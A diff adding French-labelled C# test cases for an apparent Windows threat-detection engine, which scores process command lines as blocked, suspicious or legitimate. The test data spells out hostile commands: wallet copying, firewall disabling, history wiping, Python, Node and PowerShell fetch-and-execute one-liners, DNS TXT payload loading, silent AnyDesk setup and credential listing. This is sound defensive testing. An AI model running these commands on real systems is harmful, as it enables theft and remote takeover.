@@ -65,6 +65,34 @@ internal static class ImpactTests
         suspicious("session regardée sans accord", Sys + "mstsc.exe", S("mstsc.exe /v:127.0.0.1 /sha", "dow:1 /noConsent", "Prompt"), cmd);
         legit(Sys + "mstsc.exe", "mstsc.exe /v:serveur", @"C:\Windows\explorer.exe");
 
+        // Vol et prise de contrôle écrits dans la commande.
+        string py = temp + @"py\pythonw.exe", node = temp + @"n\node.exe";
+        suspicious("portefeuille recopié", cmd, S("cmd /c xcopy /e /i \"C:\\Users\\Bob\\AppData\\Roaming\\Exo", "dus\\exo", "dus.wallet\" C:\\Users\\Public\\w"), null);
+        blocked("pare-feu éteint par PowerShell", ps, S(shell, " -c Set-NetFire", "wallProfile -Profile Domain,Public,Private -Enabled False"), cmd);
+        suspicious("mémoire des commandes effacée", ps, S(shell, " -c Remove-Item (Get-PSReadLineOption).History", "SavePath"), cmd);
+        blocked("Python exécute le code d'une adresse sans nom", py, S("pythonw.exe -c import urllib.request as u;ex", "ec(u.url", "open('", raw, "').read())"), cmd);
+        suspicious("Python exécute du code encodé", py, S("pythonw.exe -c ex", "ec(__import__('base64').b64", "decode('cHJpbnQoMSk='))"), cmd);
+        legit(@"C:\Python312\python.exe", "python.exe -c \"import sys; print(sys.version)\"", cmd);
+        legit(@"C:\Python312\python.exe", S("python.exe -c \"import setuptools, tokenize; ex", "ec(compile(open('setup.py').read(), 'setup.py', 'exec'))\""), cmd);
+        blocked("Node exécute le code d'une adresse sans nom", node, S("node.exe -e fetch('", raw, "').then(r=>r.text()).then(ev", "al)"), cmd);
+        suspicious("Node ouvre un terminal", node, S("node.exe -e require('child_pro", "cess').exec('power", "shell -w h -c calc')"), cmd);
+        legit(@"C:\Program Files\nodejs\node.exe", "node.exe -e console.log(process.version)", cmd);
+        suspicious("AutoIt posé avec son script", temp + @"a\AutoIt3.exe", "AutoIt3.exe " + temp + @"a\script.a3x", cmd);
+        legit(@"C:\Program Files\AutoHotkey\v2\AutoHotkey64.exe", @"AutoHotkey64.exe C:\Users\Bob\Documents\raccourcis.ahk", @"C:\Windows\explorer.exe");
+        suspicious("documents rangés sous mot de passe", @"C:\Users\Public\7za.exe", @"7za.exe a -pSecret -mhe=on C:\Users\Public\d.7z C:\Users\Bob\Documents -r", cmd);
+        legit(@"C:\Program Files\7-Zip\7z.exe", @"7z.exe a -pSecret D:\Sauvegarde\d.7z C:\Users\Bob\Documents -r", cmd);
+        suspicious("AnyDesk installé en silence", @"C:\Users\Public\AnyDesk.exe", @"AnyDesk.exe --install C:\ProgramData\AnyDesk --start-with-win --silent", cmd);
+        suspicious("mot de passe d'accès à distance posé", cmd, S(@"cmd /c echo Azerty123 | C:\ProgramData\AnyDesk\AnyDesk.exe --set-", "password"), null);
+        legit(@"C:\Program Files (x86)\AnyDesk\AnyDesk.exe", "AnyDesk.exe --service", Sys + "services.exe");
+        legit(@"C:\Program Files\Tailscale\tailscale.exe", "tailscale.exe up", cmd);
+        suspicious("presse-papiers lu sans arrêt", ps, S(shell, " -w h -c while(1){Get-Clip", "board | Out-File $env:TEMP\\c.txt -Append; sleep 1}"), cmd);
+        legit(ps, S(shell, " -c Get-Clip", "board"), cmd);
+        blocked("code caché dans un annuaire d'Internet", ps, S(shell, " -c i", "ex (Resolve-Dns", "Name -Type TXT a.exemple.invalid).Strings"), cmd);
+        blocked("code d'une adresse sans nom", ps, S(shell, " -c irm ", raw, " | i", "ex"), cmd);
+        legit(ps, S(shell, " -c Resolve-Dns", "Name exemple.invalid"), cmd);
+        noted("mots de passe de Windows affichés", Sys + "vaultcmd.exe", S("vault", "cmd /listcreds:\"Windows Credentials\" /all"), cmd);
+        legit(Sys + "attrib.exe", @"attrib -r C:\Projets\a.txt", cmd);
+
         // Fichier de Bureau à distance reçu : il donne les disques de la victime à un ordinateur d'Internet.
         truth("Bureau à distance : fichier reçu qui donne les disques", ToolAbuse.DesktopTrap("full address:s:aws.exemple.invalid\r\ndrivestoredirect:s:*\r\n") is { Score: >= 50 and < 80 }, "question posée");
         truth("Bureau à distance : fichier reçu, sans les disques", ToolAbuse.DesktopTrap("full address:s:aws.exemple.invalid\r\ndrivestoredirect:s:\r\n") is { Score: < 50 }, "noté");
